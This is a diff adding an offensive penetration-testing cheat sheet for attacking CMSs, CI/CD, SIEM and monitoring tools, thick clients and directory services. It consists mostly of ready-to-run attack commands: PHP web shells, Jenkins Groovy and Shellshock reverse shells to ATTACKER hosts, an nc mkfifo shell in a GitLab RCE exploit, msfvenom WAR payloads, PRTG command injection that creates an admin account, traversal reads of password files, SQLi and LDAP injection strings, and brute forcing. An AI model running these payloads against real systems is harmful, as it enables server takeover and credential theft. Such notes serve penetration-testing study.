@@ -1,0 +1,255 @@
+==================================================================
+ATTACKING COMMON APPLICATIONS -- CHEAT SHEET
+CMS | CI/CD | SIEM | Network Monitoring | Thick Clients | Directory Services
+==================================================================
+
+##################################################################
+# 0. DISCOVERY AT SCALE
+##################################################################
+nmap -p 80,443,8000,8080,8180,8888,10000 --open -oA web_discovery -iL scope_list
+# -> feed Nmap XML into EyeWitness or Aquatone to screenshot every web host at once
+
+##################################################################
+# 1. WORDPRESS (~32% of the internet; 89% of CVEs are in plugins)
+##################################################################
+curl -s http://TARGET | grep WordPress
+curl -s http://TARGET/ | grep -E "themes|plugins"
+# wp-login.php username oracle:
+#   "password for username admin is incorrect"  -> valid user
+#   "username X is not registered on this site" -> invalid user
+
+sudo wpscan --url http://TARGET --enumerate --api-token <token>
+sudo wpscan --password-attack xmlrpc -t 20 -U john -P rockyou.txt --url http://TARGET
+
+# Theme editor RCE (admin creds required):
+system($_GET['dcfdd5e021a869fcc6dfaef8bf31377e']);
+curl http://TARGET/wp-content/themes/twentynineteen/404.php?0=id
+# msf: exploit/unix/webapp/wp_admin_shell_upload (set VHOST for vhost labs)
+
+# Known plugin bugs: mail-masta <=1.0 unauth LFI (?pl=/etc/passwd), SQLi
+#                     wpDiscuz 7.0.4 unauth RCE via MIME-bypass upload (CVE-2020-24186)
+
+##################################################################
+# 2. JOOMLA
+##################################################################
+curl -s http://TARGET/ | grep Joomla
+curl -s http://TARGET/administrator/manifests/files/joomla.xml | xmllint --format -
+droopescan scan joomla --url http://TARGET/
+# login: /administrator/index.php, generic error only -> brute force (joomla-brute.py)
+
+# Template editor RCE (admin creds required):
+system($_GET['dcfdd5e021a869fcc6dfaef8bf31377e']);
+curl http://TARGET/templates/protostar/error.php?dcfdd5e021a869fcc6dfaef8bf31377e=id
+
+# CVE-2019-10945 (1.5.0-3.9.4): authenticated directory traversal + file deletion
+
+##################################################################
+# 3. DRUPAL
+##################################################################
+curl -s http://TARGET | grep Drupal     # /node/<id> URIs are a tell
+droopescan scan drupal -u http://TARGET
+
+# PHP Filter module RCE (<8, admin access): enable module, Basic page, Text format = PHP code
+<?php system($_GET['dcfdd5e021a869fcc6dfaef8bf31377e']); ?>
+
+# Backdoored module upload: shell.php + .htaccess inside a legit module (e.g. CAPTCHA),
+# re-archive, install via Extend, hit /modules/captcha/shell.php?...=id
+
+# Drupalgeddon trio:
+#   CVE-2014-3704 Drupalgeddon  -- pre-auth SQLi -> create admin user
+#   CVE-2018-7600 Drupalgeddon2 -- unauth RCE (registration input sanitization)
+#   CVE-2018-7602 Drupalgeddon3 -- authenticated RCE via Form API (needs node-delete rights)
+python2.7 drupalgeddon.py -t http://TARGET -u hacker -p pwnd
+python3 drupalgeddon2.py
+
+##################################################################
+# 4. TOMCAT
+##################################################################
+curl -s http://TARGET:8080/docs/ | grep Tomcat
+# key files: conf/tomcat-users.xml (creds+roles), WEB-INF/web.xml (routes->classes)
+
+use auxiliary/scanner/http/tomcat_mgr_login
+set RHOSTS <ip>; set RPORT 8180; set VHOST <vhost>; set stop_on_success true
+
+zip -r backup.war cmd.jsp
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<ip> LPORT=4443 -f war > backup.war
+# deploy via /manager/html -> /backup/cmd.jsp?cmd=id -> Undeploy to clean up
+
+# Ghostcat CVE-2020-1938: unauth LFI via AJP (port 8009), reads confined to webapps/
+tomcat-ajp.lfi.py host -p 8009 -f WEB-INF/web.xml
+
+##################################################################
+# 5. JENKINS (often runs as SYSTEM/root)
+##################################################################
+# Script Console RCE: http://host:8000/script -- arbitrary Groovy
+def cmd = 'id'
+def sout = new StringBuffer(), serr = new StringBuffer()
+def proc = cmd.execute()
+proc.consumeProcessOutput(sout, serr); proc.waitForOrKill(1000); println sout
+
+# Groovy reverse shell (Linux):
+r = Runtime.getRuntime()
+p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/ATTACKER/8443;cat <&5 | while read line; do $line 2>&5 >&5; done"] as String[])
+p.waitFor()
+
+# CVE-2018-1999002 + CVE-2019-1003000 chain: pre-auth RCE bypassing sandbox (2.137)
+
+##################################################################
+# 6. SPLUNK (ships Python on every install)
+##################################################################
+# Web UI :8000, REST/mgmt API :8089. Trial -> unauthenticated "free" tier after 60 days.
+# Default (older): admin:changeme
+
+# Custom app with a scripted input:
+splunk_shell/bin/rev.py (or run.bat/run.ps1), splunk_shell/default/inputs.conf
+[script://./bin/rev.py]
+disabled = 0
+interval = 10
+sourcetype = shell
+tar -cvzf updater.tar.gz splunk_shell/
+# upload via "Install app from file" -- fires automatically, start your listener first
+# deployment server -> drop app into $SPLUNK_HOME/etc/deployment-apps to hit all forwarders
+
+##################################################################
+# 7. PRTG NETWORK MONITOR (default prtgadmin:prtgadmin)
+##################################################################
+# CVE-2018-9276: authenticated command injection via Notifications
+# Setup > Account Settings > Notifications > Add new > EXECUTE PROGRAM > any demo .ps1
+# Parameter field: test.txt;net user prtgadm1 Pwn3d_by_PRTG! /add;net localgroup administrators prtgadm1 /add
+sudo crackmapexec smb <ip> -u prtgadm1 -p 'Pwn3d_by_PRTG!'
+
+##################################################################
+# 8. OSTICKET (pivot, not exploit)
+##################################################################
+# Submit a ticket -> get assigned email (e.g. 940288@target.local)
+# -> self-register on exposed Slack/GitLab/wiki requiring a company email
+# -> read the confirmation inside the ticket
+# Watch for agents resetting passwords to a standard "new joiner" value in plaintext
+# Export the address book for password spraying lists
+
+##################################################################
+# 9. GITLAB
+##################################################################
+# version only visible via /help when logged in; check /explore unauthenticated
+./gitlab_userenum.sh --url http://TARGET:8081/ --userlist users.txt
+# /users/sign_up "Email has already been taken" = username/email oracle
+
+# Authenticated RCE, GitLab CE <=13.10.2 (ExifTool):
+python3 gitlab_13_10_2_rce.py -t http://TARGET:8081 -u mrb3n -p password1 \
+  -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc ATTACKER 8443 >/tmp/f'
+# default lockout: 10 attempts / 10 min unlock (max_login_attempts, from 16.6+ configurable)
+
+##################################################################
+# 10. CGI & SHELLSHOCK
+##################################################################
+# Tomcat CGI CVE-2019-0232 (Windows, enableCmdLineArguments on):
+ffuf -w /usr/share/dirb/wordlists/common.txt -u http://TARGET:8080/cgi/FUZZ.bat
+http://TARGET:8080/cgi/welcome.bat?&dir
+http://TARGET:8080/cgi/welcome.bat?&c%3A%5Cwindows%5Csystem32%5Cwhoami.exe   # URL-encode bypass
+
+# Shellshock CVE-2014-6271 (Bash <4.3):
+gobuster dir -u http://TARGET/cgi-bin/ -w small.txt -x cgi
+curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' http://TARGET/cgi-bin/access.cgi
+curl -H 'User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/ATTACKER/7777 0>&1' http://TARGET/cgi-bin/access.cgi
+
+##################################################################
+# 11. THICK CLIENT APPLICATIONS
+##################################################################
+# Static/info: CFF Explorer, Detect It Easy, Strings, ProcMon
+# Reversing:   Ghidra, IDA, x64dbg, dnSpy (.NET), JD-GUI/JADX (Java), Frida, de4dot
+# Network:     Wireshark, tcpdump, TCPView, Burp Suite
+
+# Recovering hardcoded creds from a dropped+deleted temp file:
+#  1. ProcMon on the launcher -> spot CreateFile/delete in %TEMP%
+#  2. Lock Temp folder ACL (deny Delete) to catch the artifact
+#  3. x64dbg: Options > Preferences, uncheck all except Exit Breakpoint
+#     -> Follow in Memory Map -> find MZ-signed region -> Dump Memory to File
+#  4. de4dot the dump -> open cleaned binary in dnSpy -> read plaintext creds
+
+# 3-tier JAR client: SQLi + Path Traversal
+#  - Extract JAR, grep beans.xml/config for host:port and secrets
+#  - Signed JAR: strip digests from META-INF/MANIFEST.MF, delete .RSA/.SF,
+#    rebuild: jar -cmf MANIFEST.MF app.jar *
+#  - Path traversal: decompile with JD-GUI, patch folder arg to "..", recompile
+#    single .class, swap back into the JAR
+#  - SQLi: username concatenated unsanitized server-side even though client
+#    hashes the password -> abc' UNION SELECT 1,'abc','a@b.com','abc','admin
+
+##################################################################
+# 12. COLDFUSION
+##################################################################
+# Ports: 80/443, 8500 (SSL), 1935 (RPC), 5500 (server monitor). Tells: .cfm/.cfc, CFIDE/
+searchsploit adobe coldfusion
+
+# CVE-2010-2861 directory traversal via locale param:
+http://TARGET:8500/CFIDE/administrator/settings/mappings.cfm?locale=../../../../../../../ColdFusion8/lib/password.properties
+python2 14641.py <target> 8500 "../../../../../../../../ColdFusion8/lib/password.properties"
+
+# CVE-2009-2265 unauth RCE via FCKeditor upload:
+/CFIDE/scripts/ajax/FCKeditor/editor/filemanager/connectors/cfm/upload.cfm?Command=FileUpload&Type=File
+python3 50057.py
+
+##################################################################
+# 13. IIS TILDE ENUMERATION (8.3 short names)
+##################################################################
+java -jar iis_shortname_scanner.jar 0 5 http://TARGET/
+egrep -r ^transf /usr/share/wordlists/* | sed 's/^[^:]*://' > /tmp/list.txt
+gobuster dir -u http://TARGET/ -w /tmp/list.txt -x .aspx,.asp
+
+##################################################################
+# 14. LDAP & LDAP INJECTION
+##################################################################
+ldapsearch -H ldap://host:389 -D "cn=admin,dc=target,dc=local" -w secret123 \
+  -b "ou=people,dc=target,dc=local" "(mail=john.doe@target.local)"
+# metacharacters: * (wildcard) ( ) (group) | (OR) & (AND)
+# try username=* or password=* against an LDAP-backed login form
+
+##################################################################
+# 15. WEB MASS ASSIGNMENT
+##################################################################
+{ "user": { "username": "hacker", "email": "hacker@example.com", "admin": true } }
+# real example: POST /register username=new&password=test&confirmed=test
+#   (server trusts an unvalidated "confirmed" field to bypass admin approval)
+
+##################################################################
+# 16. APPS CONNECTING TO SERVICES (binary creds)
+##################################################################
+# ELF: gdb-peda, break on the connect call (e.g. SQLDriverConnect), read the register
+gdb ./binary
+gdb-peda$ set disassembly-flavor intel
+gdb-peda$ disas main
+gdb-peda$ b *<call address>
+gdb-peda$ run
+
+# .NET DLL: open directly in dnSpy, read the controller/connection-string class
+Get-FileMetaData .\x.dll   # confirms .NET assembly first
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+A CMS login page leaks "wrong password" vs "no such user"
+  -> Username enumeration (WordPress, often others too)
+
+Tomcat/manager, Jenkins, PRTG, Splunk, GitLab admin panel reachable
+  -> Try default/weak creds first, then brute-force -- built-in functionality
+     almost always converts admin access into RCE
+
+A support ticket system lets you create a ticket
+  -> Use the assigned company email to register on other exposed internal services
+
+A Git repo (GitLab/GitHub/Bitbucket) is reachable, even just /explore
+  -> Hunt for hardcoded secrets before looking for a CVE
+
+A legacy IIS site, or an old (CGI/ColdFusion) app surfaces
+  -> Check Shellshock, tilde enumeration, and directory traversal first --
+     these are often faster wins than a core RCE CVE
+
+A desktop/thick-client app is found on a share or during internal testing
+  -> Static analysis (strings, ProcMon) before reversing; check for a 3-tier
+     architecture (web-style bugs: SQLi, path traversal) vs 2-tier (direct DB creds)
+
+A login form sits in front of LDAP or a Rails-style ORM
+  -> Test wildcard (*) injection for LDAP, extra JSON fields for mass assignment
+
+==================================================================
